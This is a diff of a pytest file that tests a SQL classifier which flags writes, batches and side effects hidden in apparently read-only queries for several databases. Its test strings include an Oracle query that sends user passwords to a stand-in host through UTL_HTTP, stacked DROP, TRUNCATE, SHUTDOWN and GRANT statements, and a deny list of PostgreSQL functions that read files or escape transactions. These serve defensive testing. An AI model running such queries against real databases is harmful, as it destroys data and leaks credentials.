@@ -11,7 +11,16 @@ from __future__ import annotations
 
 import pytest
 
-from orogen_qgis.sqltext import SqlLexError, classify, split_statements, tokenize
+from orogen_qgis.sqltext import (
+    SqlLexError,
+    calls,
+    classify,
+    embedded_statements,
+    escapes_transaction,
+    pg_side_effect,
+    split_statements,
+    tokenize,
+)
 
 # Pure Python, but only the QGIS CI jobs collect this package's tests (see conftest.py).
 pytestmark = pytest.mark.qgis
@@ -289,3 +298,198 @@ def test_dropped_schemas_and_sqlite_files() -> None:
     assert classify("attach database '/tmp/' || 'x.db' as o", "sqlite").files == [None]
     assert classify("vacuum into (select path from p)", "sqlite").files == [None]
     assert classify("select 1", "sqlite").files == []
+
+
+# ----------------------------------------------------------------------------------------
+# Databases with no server-side guard: stricter rules, from each vendor's grammar
+# ----------------------------------------------------------------------------------------
+
+#: Queries each vendor's documentation gives as plain reads: they must stay reads.
+MSSQL_READS = [
+    "SELECT TOP (10) [name], [object_id] FROM sys.tables WITH (NOLOCK) ORDER BY [name]",
+    "SELECT geom.STArea() AS area, geom.STAsText() FROM dbo.parcels WHERE geom.STIsValid() = 1",
+    "WITH cte AS (SELECT id, ROW_NUMBER() OVER (ORDER BY id) AS n FROM dbo.t) "
+    "SELECT * FROM cte WHERE n <= 5",
+    "SELECT a FROM t1 UNION ALL SELECT a FROM t2 EXCEPT SELECT a FROM t3",
+    "SELECT * FROM t WHERE a IN (SELECT b FROM u) OPTION (USE HINT ('DISABLE_OPTIMIZER_ROWGOAL'))",
+    "SELECT [set], [exec], [use] FROM [declare] WHERE [if] = 1",
+    "SELECT IIF(a > 1, 'x', 'y'), CASE WHEN a = 1 THEN 2 ELSE 3 END FROM t",
+    "SELECT * FROM t ORDER BY id OFFSET 10 ROWS FETCH NEXT 5 ROWS ONLY",
+    "SELECT sp_id, xp_level FROM species FOR JSON PATH",
+]
+#: One "statement" to a splitter at semicolons; Transact-SQL sees more, or a write.
+MSSQL_WRITES = {
+    "SELECT 1 DROP TABLE dbo.parcels": "drop",
+    "SELECT 1 EXEC('DROP TABLE dbo.parcels')": "EXEC",
+    "SELECT 1 EXECUTE sp_executesql N'DELETE FROM dbo.parcels'": "EXECUTE",
+    "SELECT * INTO dbo.copy FROM dbo.parcels": "into",
+    "SELECT * FROM OPENROWSET('SQLNCLI', 'Server=x;Trusted_Connection=yes;', 'DELETE FROM t')": (
+        "OPENROWSET"
+    ),
+    "SELECT * FROM OPENQUERY(linked, 'UPDATE t SET a = 1')": "OPENQUERY",
+    "SELECT * FROM OPENDATASOURCE('SQLNCLI', 'Data Source=x').db.dbo.t": "OPENDATASOURCE",
+    "SELECT NEXT VALUE FOR dbo.ids": "NEXT VALUE FOR",
+    "SELECT 1 WAITFOR DELAY '00:10:00'": "WAITFOR",
+    "SELECT 1 DECLARE @x int SET @x = 1": "DECLARE",
+    "SELECT 1 IF 1 = 1 SHUTDOWN": "IF",
+    "SELECT 1 USE master": "USE",
+    "SELECT 1 GRANT CONTROL TO public": "GRANT",
+    "SELECT 1 BACKUP DATABASE gis TO DISK = 'x.bak'": "BACKUP",
+    "SELECT 1 DBCC SHRINKDATABASE (gis)": "DBCC",
+    "SELECT 1 KILL 52": "KILL",
+    "SELECT 1 BULK INSERT dbo.t FROM 'f.csv'": "insert",
+    "SELECT 1 TRUNCATE TABLE dbo.t": "truncate",
+    "SELECT 1 MERGE dbo.t USING s ON 1 = 1 WHEN MATCHED THEN DELETE": "merge",
+}
+
+
+@pytest.mark.parametrize("sql", MSSQL_READS)
+def test_sql_server_reads_stay_reads(sql: str) -> None:
+    st = classify(sql, "mssql")
+    assert st.reads_only and not st.batch and st.why_not_read is None, sql
+
+
+@pytest.mark.parametrize(("sql", "word"), list(MSSQL_WRITES.items()))
+def test_sql_server_writes_without_a_semicolon_are_seen(sql: str, word: str) -> None:
+    st = classify(sql, "mssql")
+    assert not st.reads_only, sql
+    if word.isupper():
+        assert st.why_not_read is not None and st.why_not_read.startswith(word), st.why_not_read
+
+
+def test_sql_server_batches_are_read_as_the_server_reads_them() -> None:
+    # No semicolon is needed between Transact-SQL statements.
+    assert classify("SELECT 1 SELECT 2", "mssql").batch
+    assert classify("SELECT a FROM t WHERE b IN (SELECT 1) SELECT 2", "mssql").batch
+    assert not classify("SELECT 1 UNION SELECT 2 INTERSECT SELECT 2", "mssql").batch
+    assert not classify("SELECT (SELECT 1), (SELECT 2)", "mssql").batch
+    # Data loss and targets are found past the first statement, where db.execute looks.
+    hidden = classify("SELECT 1 DROP TABLE dbo.parcels", "mssql")
+    assert hidden.data_loss == "DROP TABLE deletes data"
+    assert hidden.write_targets == [("dbo", "parcels")]
+    assert classify("PRINT 'x' TRUNCATE TABLE dbo.t", "mssql").data_loss == (
+        "TRUNCATE removes every row"
+    )
+    two = classify("UPDATE a SET x = 1 WHERE id = 1 DELETE FROM b", "mssql")
+    assert two.data_loss == "DELETE without WHERE changes every row"
+    assert two.write_targets == [(None, "a"), (None, "b")]
+    # A WHERE in the next statement does not filter the one before it.
+    assert classify("DELETE FROM b SELECT 1 WHERE 1 = 1", "mssql").data_loss is not None
+    fine = "MERGE t USING s ON t.id = s.id WHEN MATCHED THEN UPDATE SET a = s.a"
+    assert classify(fine + " WHEN NOT MATCHED BY SOURCE THEN DELETE", "mssql").data_loss is None
+    filtered = "UPDATE a SET x = 1 WHERE id = 1 DELETE FROM b WHERE id = 2"
+    assert classify(filtered, "mssql").data_loss is None
+    trigger = "CREATE TRIGGER tr ON t AFTER INSERT, UPDATE, DELETE AS IF UPDATE(a) PRINT 'x'"
+    assert classify(trigger, "mssql").data_loss is None
+    # Other databases keep their own reading: one statement ends at its semicolon.
+    assert classify("select 1 drop table t", "postgres").data_loss is None
+
+
+#: Reads from Oracle's and SAP HANA's SQL references.
+ORACLE_READS = [
+    "SELECT SDO_GEOM.SDO_AREA(c.shape, 0.005) FROM cola_markets c WHERE c.name = 'cola_a'",
+    "SELECT * FROM t WHERE ROWNUM <= 10 ORDER BY id",
+    "WITH d AS (SELECT deptno, COUNT(*) n FROM emp GROUP BY deptno) SELECT * FROM d",
+    "SELECT DBMS_LOB.SUBSTR(doc, 100, 1), DBMS_RANDOM.VALUE FROM docs",
+    "SELECT a FROM t1 MINUS SELECT a FROM t2",
+    'SELECT "FUNCTION", function FROM landuse CONNECT BY PRIOR id = parent_id',
+    "SELECT s.currval FROM dual",
+]
+ORACLE_WRITES = {
+    "SELECT * FROM emp WHERE deptno = 10 FOR UPDATE OF sal NOWAIT": "FOR UPDATE",
+    "SELECT emp_seq.NEXTVAL FROM dual": "NEXTVAL",
+    "WITH FUNCTION wipe RETURN NUMBER IS PRAGMA AUTONOMOUS_TRANSACTION; BEGIN "
+    "EXECUTE IMMEDIATE 'TRUNCATE TABLE emp'; RETURN 1; END; SELECT wipe FROM dual": (
+        "WITH FUNCTION"
+    ),
+    "SELECT DBMS_XMLGEN.GETXML('select 1 from dual') FROM dual": "DBMS_XMLGEN",
+    "SELECT UTL_HTTP.REQUEST('http://example.com/' || password) FROM users": "UTL_HTTP",
+    "SELECT SYS.DBMS_SQL.OPEN_CURSOR FROM dual": "DBMS_SQL",
+}
+HANA_READS = [
+    "SELECT shape.ST_Area(), shape.ST_AsWKT() FROM parcels WHERE shape.ST_IsValid() = 1",
+    "SELECT TOP 10 * FROM t WITH HINT (NO_USE_OLAP_PLAN)",
+    "SELECT a FROM t1 UNION DISTINCT SELECT a FROM t2",
+    "SELECT * FROM t LIMIT 10 OFFSET 5",
+]
+HANA_WRITES = {
+    "SELECT * FROM t WHERE id = 1 FOR UPDATE NOWAIT": "FOR UPDATE",
+    "SELECT * FROM t FOR SHARE LOCK": "FOR SHARE",
+    "SELECT ids.NEXTVAL FROM DUMMY": "NEXTVAL",
+    "SELECT a INTO b FROM t": "",
+}
+
+
+@pytest.mark.parametrize(
+    ("dialect", "sql"), [("oracle", q) for q in ORACLE_READS] + [("hana", q) for q in HANA_READS]
+)
+def test_oracle_and_hana_reads_stay_reads(dialect: str, sql: str) -> None:
+    st = classify(sql, dialect)  # type: ignore[arg-type]
+    assert st.reads_only and st.why_not_read is None, sql
+
+
+@pytest.mark.parametrize(
+    ("dialect", "sql", "word"),
+    [("oracle", q, w) for q, w in ORACLE_WRITES.items()]
+    + [("hana", q, w) for q, w in HANA_WRITES.items()],
+)
+def test_oracle_and_hana_selects_that_write_or_lock(dialect: str, sql: str, word: str) -> None:
+    st = classify(sql, dialect)  # type: ignore[arg-type]
+    assert not st.reads_only, sql
+    assert word in (st.why_not_read or ""), (sql, st.why_not_read)
+
+
+@pytest.mark.parametrize("dialect", ["mssql", "oracle", "hana", "generic"])
+def test_only_select_and_with_start_a_read_without_a_server_guard(dialect: str) -> None:
+    for sql in (
+        "EXPLAIN PLAN FOR SELECT * FROM t",  # Oracle and HANA write a plan table
+        "VALUES (1)",
+        "SHOW TABLES",
+        "DESCRIBE t",
+        "PRAGMA table_info(t)",
+        "CALL p()",
+        "BEGIN NULL; END",
+        "DO BEGIN SELECT 1 FROM DUMMY; END",
+        "LOCK TABLE t IN EXCLUSIVE MODE",
+    ):
+        assert not classify(sql, dialect).reads_only, (dialect, sql)  # type: ignore[arg-type]
+    assert classify("select 1 from dual", dialect).reads_only  # type: ignore[arg-type]
+    # Oracle and HANA lex like the unknown database: no nested comments, no q-quotes.
+    if dialect != "mssql":
+        with pytest.raises(SqlLexError):
+            tokenize("select q'[x]' from dual", dialect)  # type: ignore[arg-type]
+        with pytest.raises(SqlLexError):
+            classify("/* /* */ drop table t --*/ select 1", dialect)  # type: ignore[arg-type]
+
+
+# ----------------------------------------------------------------------------------------
+# PostgreSQL functions a read-only transaction does not stop
+# ----------------------------------------------------------------------------------------
+
+
+def test_calls_are_names_before_a_parenthesis() -> None:
+    sql = 'select public."Dblink_Exec" (\'x\', $$y$$), st_area(g), nextval, "set_config" from t'
+    assert calls(tokenize(sql, "postgres")) == ["dblink_exec", "st_area"]
+    refused = "dblink DBLINK_EXEC dblink_send_query lo_export pg_read_file set_config"
+    for name in (refused + " pg_advisory_lock pg_terminate_backend query_to_xml").split():
+        assert pg_side_effect(name), name
+    # The server refuses nextval and setval itself; ordinary functions are not listed.
+    allowed = "nextval setval st_area now random count currval pg_sleep current_setting"
+    for name in (allowed + " st_buffer generate_series dblinks lo_get").split():
+        assert pg_side_effect(name) is None, name
+    assert escapes_transaction("dblink_exec") and escapes_transaction("lo_export")
+    assert not escapes_transaction("set_config") and not escapes_transaction("pg_read_file")
+
+
+def test_quoted_statements_are_looked_into_but_plain_text_is_not() -> None:
+    routed = (
+        "select * from pgr_dijkstra('select id, source, target, set_config(''a'', ''b'', "
+        "false) from ways', 1, 2)"
+    )
+    inner = embedded_statements(tokenize(routed, "postgres"), "postgres")
+    assert len(inner) == 1 and "set_config" in calls(inner[0])
+    nested = "select f('select g(''select lo_import(x)'')')"
+    found = [calls(t) for t in embedded_statements(tokenize(nested, "postgres"), "postgres")]
+    assert found == [["g"], ["lo_import"]]
+    plain = "select 1 where d like 'nextval(%' or d = 'set_config(x)' or note = 'selected (a)'"
+    assert embedded_statements(tokenize(plain, "postgres"), "postgres") == []
